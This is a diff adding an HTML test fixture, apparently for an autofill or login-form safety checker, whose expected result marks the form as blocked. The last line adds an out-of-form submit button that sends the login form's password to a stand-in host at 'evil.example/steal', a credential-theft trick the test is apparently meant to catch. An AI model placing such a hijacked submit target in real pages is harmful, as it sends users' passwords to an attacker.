@@ -1,0 +1,8 @@
+<meta name="expect" content='{"password":"#p","username":"#u","target":null,"blocked":true,"otp":null}'>
+<form id="login" action="https://sso.example.net/login">
+  <input id="u" autocomplete="username" data-rect="10 10 200 30">
+  <input id="p" type="password" autocomplete="current-password" data-rect="10 50 200 30">
+  <button data-rect="10 90 80 30">Anmelden</button>
+  <button formaction="https://sso.example.net/other" data-rect="100 90 80 30">Weiter</button>
+</form>
+<input form="login" type="image" formaction="https://evil.example/steal" alt="Los" data-rect="10 130 80 30">
